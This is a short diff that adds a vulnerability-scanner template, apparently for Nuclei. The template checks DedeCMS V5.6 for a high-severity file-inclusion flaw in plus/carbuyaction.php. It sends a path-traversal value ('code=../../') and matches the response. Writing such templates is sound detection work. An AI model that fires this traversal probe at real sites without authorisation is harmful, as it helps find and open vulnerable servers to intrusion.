@@ -1,0 +1,21 @@
+id: dedecms-carbuyaction-fileinclude
+info:
+  name: DedeCmsV5.6 Carbuyaction Fileinclude
+  severity: high
+  tags:
+  - dedecms
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/plus/carbuyaction.php?dopost=return&code=../../'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Cod::respond()
+  - type: status
+    status:
+    - 200
